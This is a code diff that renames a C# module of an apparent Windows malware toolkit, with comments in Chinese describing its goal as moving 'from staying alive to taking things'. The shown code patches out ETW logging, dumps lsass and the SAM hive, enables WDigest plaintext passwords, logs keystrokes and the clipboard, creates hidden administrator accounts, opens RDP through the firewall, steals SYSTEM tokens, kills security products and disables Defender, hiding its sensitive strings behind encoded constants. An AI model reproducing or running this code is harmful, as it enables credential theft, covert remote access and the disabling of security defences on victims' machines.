@@ -1,16 +1,16 @@
-// YjEvasion3.cs，对抗层第三批：检测对抗 / 凭据获取 / 账户与远程 / 杀软对抗
+// YjEvasionCred.cs，对抗层第三批：检测对抗 / 凭据获取 / 账户与远程 / 杀软对抗
 //
 // 分工
 //   YjEvasion.cs  = 启动期门禁 + 内存补丁 + 基础环境检测
-//   YjEvasion2.cs = 深度反分析 / 持久化 / 痕迹清理 / 注入
-//   YjEvasion3.cs = 本文件：从「活着」到「拿走东西」
+//   YjEvasionDeep.cs = 深度反分析 / 持久化 / 痕迹清理 / 注入
+//   YjEvasionCred.cs = 本文件：从「活着」到「拿走东西」
 //                   ① ETW 全量静音 / PEB 三改
 //                   ② lsass 转储 / SAM 转储 / WDigest / 键盘 / 剪贴板
 //                   ③ 隐藏管理员 / RDP / token 窃取
 //                   ④ 安全产品枚举 / 终止 / 关 Defender
 //
 // 需要管理员权限的动作先判 Evasion.IsElv()，不给就明确报错，不静默失败。
-// 敏感字符串全部走 YjStrings3.K* + Evasion.Dec()，产物里不留明文。
+// 敏感字符串全部走 YjStringsCred.K* + Evasion.Dec()，产物里不留明文。
 // 语言限制：csc 4.0 只到 C# 5，禁 async/await、字符串插值、nameof。
 
 using System;
@@ -24,7 +24,7 @@ using Microsoft.Win32;
 
 namespace Yj
 {
-    public static class Evasion3
+    public static class EvasionCred
     {
         // ============================================================ 助手 ==
         static string D(string b64) { return Evasion.Dec(b64); }
@@ -279,19 +279,19 @@ namespace Yj
         public static string EtwAll()
         {
             var log = new StringBuilder();
-            IntPtr ntdll = GetModuleHandleA(D(YjStrings3.K34));    // ntdll
-            IntPtr adv = GetModuleHandleA(D(YjStrings3.K33));      // advapi32
+            IntPtr ntdll = GetModuleHandleA(D(YjStringsCred.K34));    // ntdll
+            IntPtr adv = GetModuleHandleA(D(YjStringsCred.K33));      // advapi32
             if (ntdll == IntPtr.Zero) return "拿不到 ntdll 句柄";
 
             byte[] ret0 = { 0x33, 0xC0, 0xC3 };                     // xor eax,eax; ret
 
             // ntdll 侧：EtwEventWrite / Full / Ex / String / NtTraceEvent
             string[] ntdllFns = {
-                D(YjStrings3.K72),   // EtwEventWrite
-                D(YjStrings3.K79),   // EtwEventWriteFull
-                D(YjStrings3.K80),   // EtwEventWriteEx
-                D(YjStrings3.K81),   // EtwEventWriteString
-                D(YjStrings3.K82),   // NtTraceEvent
+                D(YjStringsCred.K72),   // EtwEventWrite
+                D(YjStringsCred.K79),   // EtwEventWriteFull
+                D(YjStringsCred.K80),   // EtwEventWriteEx
+                D(YjStringsCred.K81),   // EtwEventWriteString
+                D(YjStringsCred.K82),   // NtTraceEvent
             };
             foreach (string fn in ntdllFns)
             {
@@ -422,23 +422,23 @@ namespace Yj
             var log = new StringBuilder();
             EnablePriv("SeDebugPrivilege");
 
-            int pid = FindPidByName(D(YjStrings3.K08));       // lsass.exe
+            int pid = FindPidByName(D(YjStringsCred.K08));       // lsass.exe
             if (pid <= 0) return "找不到 lsass.exe 进程";
             log.AppendLine("lsass.exe pid = " + pid);
 
             if (outPath == null || outPath.Length == 0)
                 outPath = Path.Combine(Path.GetTempPath(),
-                                       D(YjStrings3.K173) + "_" + DateTime.Now.ToString("HHmmss") + ".dmp");
+                                       D(YjStringsCred.K173) + "_" + DateTime.Now.ToString("HHmmss") + ".dmp");
 
             string sysDir = Environment.GetFolderPath(Environment.SpecialFolder.System);
-            string comsvcs = Path.Combine(sysDir, D(YjStrings3.K09));   // comsvcs.dll
+            string comsvcs = Path.Combine(sysDir, D(YjStringsCred.K09));   // comsvcs.dll
             if (!File.Exists(comsvcs))
                 return "找不到 comsvcs.dll（" + comsvcs + "），本机可能被裁剪过组件";
 
             // rundll32 comsvcs.dll,MiniDump <pid> <path> full
             string args = comsvcs + ",MiniDump " + pid + " " + outPath + " full";
             log.AppendLine("执行: rundll32.exe " + args);
-            string cap = Util.RunCapture(SysExe(D(YjStrings3.K102)), args, 60000);
+            string cap = Util.RunCapture(SysExe(D(YjStringsCred.K102)), args, 60000);
             if (cap.Trim().Length > 0) log.AppendLine("输出: " + cap.Trim());
 
             // 等一会儿让 dump 落盘
@@ -489,7 +489,7 @@ namespace Yj
             EnablePriv("SeBackupPrivilege");
 
             if (outDir == null || outDir.Length == 0)
-                outDir = Path.Combine(Path.GetTempPath(), D(YjStrings3.K173));
+                outDir = Path.Combine(Path.GetTempPath(), D(YjStringsCred.K173));
             try { Directory.CreateDirectory(outDir); }
             catch (Exception ex) { return "建目录失败: " + ex.Message; }
 
@@ -497,7 +497,7 @@ namespace Yj
             foreach (string h in hives)
             {
                 string dst = Path.Combine(outDir, h.ToLowerInvariant() + ".hiv");
-                string cap = Util.RunCapture(SysExe(D(YjStrings3.K53)),
+                string cap = Util.RunCapture(SysExe(D(YjStringsCred.K53)),
                     "save HKLM\\" + h + " " + dst + " /y", 30000);
                 if (File.Exists(dst))
                 {
@@ -534,10 +534,10 @@ namespace Yj
             try
             {
                 using (RegistryKey k = Registry.LocalMachine.CreateSubKey(
-                    D(YjStrings3.K109)))
+                    D(YjStringsCred.K109)))
                 {
                     if (k == null) return "打不开 WDigest 注册表键";
-                    k.SetValue(D(YjStrings3.K90), enable ? 1 : 0, RegistryValueKind.DWord);
+                    k.SetValue(D(YjStringsCred.K90), enable ? 1 : 0, RegistryValueKind.DWord);
                 }
                 var sb = new StringBuilder();
                 sb.AppendLine("WDigest\\UseLogonCredential = " + (enable ? "1" : "0"));
@@ -621,7 +621,7 @@ namespace Yj
             sb.AppendLine("===== 结束，共 " + chars + " 个按键 =====");
 
             if (outPath == null || outPath.Length == 0)
-                outPath = Path.Combine(Path.GetTempPath(), D(YjStrings3.K112));  // yj_kl.txt
+                outPath = Path.Combine(Path.GetTempPath(), D(YjStringsCred.K112));  // yj_kl.txt
             try
             {
                 File.AppendAllText(outPath, sb.ToString(), Encoding.UTF8);
@@ -682,7 +682,7 @@ namespace Yj
             if (seconds <= 0) seconds = 60;
             if (seconds > 3600) seconds = 3600;
             if (outPath == null || outPath.Length == 0)
-                outPath = Path.Combine(Path.GetTempPath(), D(YjStrings3.K113));  // yj_clip.txt
+                outPath = Path.Combine(Path.GetTempPath(), D(YjStringsCred.K113));  // yj_clip.txt
 
             var hits = new List<string>();
             string last = null;
@@ -759,12 +759,12 @@ namespace Yj
             if (pass == null || pass.Length == 0) return "请用 pass= 指定密码";
 
             var log = new StringBuilder();
-            string net = SysExe(D(YjStrings3.K135));                  // net.exe
+            string net = SysExe(D(YjStringsCred.K135));                  // net.exe
 
             string o1 = Util.RunCapture(net, "user " + user + " " + pass + " /add", 20000);
             log.AppendLine("net user /add : " + (o1.Trim().Length == 0 ? "成功" : o1.Trim()));
 
-            string o2 = Util.RunCapture(net, "localgroup " + D(YjStrings3.K137) +
+            string o2 = Util.RunCapture(net, "localgroup " + D(YjStringsCred.K137) +
                                              " " + user + " /add", 20000);
             log.AppendLine("加入管理员组  : " + (o2.Trim().Length == 0 ? "成功" : o2.Trim()));
 
@@ -773,7 +773,7 @@ namespace Yj
                 try
                 {
                     using (RegistryKey k = Registry.LocalMachine.CreateSubKey(
-                        D(YjStrings3.K138)))
+                        D(YjStringsCred.K138)))
                     {
                         if (k != null)
                         {
@@ -798,13 +798,13 @@ namespace Yj
             if (!Evasion.IsElv()) return "需要管理员权限";
             if (user == null || user.Length == 0) return "请用 user= 指定用户名";
             var log = new StringBuilder();
-            string net = SysExe(D(YjStrings3.K135));
+            string net = SysExe(D(YjStringsCred.K135));
             string o = Util.RunCapture(net, "user " + user + " /delete", 20000);
             log.AppendLine("net user /delete : " + (o.Trim().Length == 0 ? "成功" : o.Trim()));
             try
             {
                 using (RegistryKey k = Registry.LocalMachine.OpenSubKey(
-                    D(YjStrings3.K138), true))
+                    D(YjStringsCred.K138), true))
                 {
                     if (k != null) { k.DeleteValue(user, false); log.AppendLine("隐藏项已清除"); }
                 }
@@ -832,10 +832,10 @@ namespace Yj
             try
             {
                 using (RegistryKey k = Registry.LocalMachine.CreateSubKey(
-                    D(YjStrings3.K110)))                               // Terminal Server
+                    D(YjStringsCred.K110)))                               // Terminal Server
                 {
                     if (k != null)
-                        k.SetValue(D(YjStrings3.K91), enable ? 0 : 1, RegistryValueKind.DWord);
+                        k.SetValue(D(YjStringsCred.K91), enable ? 0 : 1, RegistryValueKind.DWord);
                 }
                 log.AppendLine("fDenyTSConnections = " + (enable ? "0（允许）" : "1（禁止）"));
             }
@@ -846,7 +846,7 @@ namespace Yj
                 try
                 {
                     using (RegistryKey k = Registry.LocalMachine.CreateSubKey(
-                        D(YjStrings3.K111)))                           // RDP-Tcp
+                        D(YjStringsCred.K111)))                           // RDP-Tcp
                     {
                         if (k != null)
                             k.SetValue("UserAuthentication", 0, RegistryValueKind.DWord);
@@ -860,7 +860,7 @@ namespace Yj
                     "advfirewall firewall add rule name=\"YjRDP\" dir=in action=allow protocol=TCP localport=3389", 20000);
                 log.AppendLine("防火墙 3389  : " + (o.Trim().Length == 0 ? "已放行" : o.Trim()));
 
-                string net = SysExe(D(YjStrings3.K135));
+                string net = SysExe(D(YjStringsCred.K135));
                 string u = Environment.UserName;
                 Util.RunCapture(net, "localgroup \"Remote Desktop Users\" \"" + u + "\" /add", 15000);
                 log.AppendLine("用户 " + u + " 已加入 Remote Desktop Users");
@@ -891,8 +891,8 @@ namespace Yj
             var log = new StringBuilder();
             if (pid <= 0)
             {
-                pid = FindPidByName(D(YjStrings3.K105));        // winlogon.exe
-                if (pid <= 0) pid = FindPidByName(D(YjStrings3.K08));  // lsass.exe
+                pid = FindPidByName(D(YjStringsCred.K105));        // winlogon.exe
+                if (pid <= 0) pid = FindPidByName(D(YjStringsCred.K08));  // lsass.exe
             }
             if (pid <= 0) return "找不到可用于窃取 token 的 SYSTEM 进程";
 
@@ -1034,7 +1034,7 @@ namespace Yj
             // ② 进程匹配
             sb.AppendLine();
             sb.AppendLine("===== ② 运行中的安全进程 =====");
-            string[] names = Evasion.Sp(YjStrings3.K163);
+            string[] names = Evasion.Sp(YjStringsCred.K163);
             var procs = Process.GetProcesses();
             int found = 0;
             foreach (Process p in procs)
@@ -1086,7 +1086,7 @@ namespace Yj
             EnablePriv("SeDebugPrivilege");
 
             var sb = new StringBuilder();
-            string[] names = Evasion.Sp(YjStrings3.K163);
+            string[] names = Evasion.Sp(YjStringsCred.K163);
             var procs = Process.GetProcesses();
             int killed = 0, denied = 0;
 
@@ -1158,11 +1158,11 @@ namespace Yj
             try
             {
                 using (RegistryKey k = Registry.LocalMachine.CreateSubKey(
-                    D(YjStrings3.K127)))                                // Policies\...\Defender
+                    D(YjStringsCred.K127)))                                // Policies\...\Defender
                 {
                     if (k != null)
                     {
-                        k.SetValue(D(YjStrings3.K126), restore ? 0 : 1, RegistryValueKind.DWord);
+                        k.SetValue(D(YjStringsCred.K126), restore ? 0 : 1, RegistryValueKind.DWord);
                         sb.AppendLine("① 策略 DisableAntiSpyware = " + (restore ? "0" : "1"));
                     }
                 }
@@ -1172,7 +1172,7 @@ namespace Yj
             // ② Set-MpPreference 逐项
             if (!restore)
             {
-                string cmd = D(YjStrings3.K125);                        // 一长串 Set-MpPreference
+                string cmd = D(YjStringsCred.K125);                        // 一长串 Set-MpPreference
                 string o = Util.RunCapture(PsExe(),
                     "-NoProfile -ExecutionPolicy Bypass -Command \"" + cmd + "\" 2>&1", 30000);
                 sb.AppendLine("② Set-MpPreference : " +
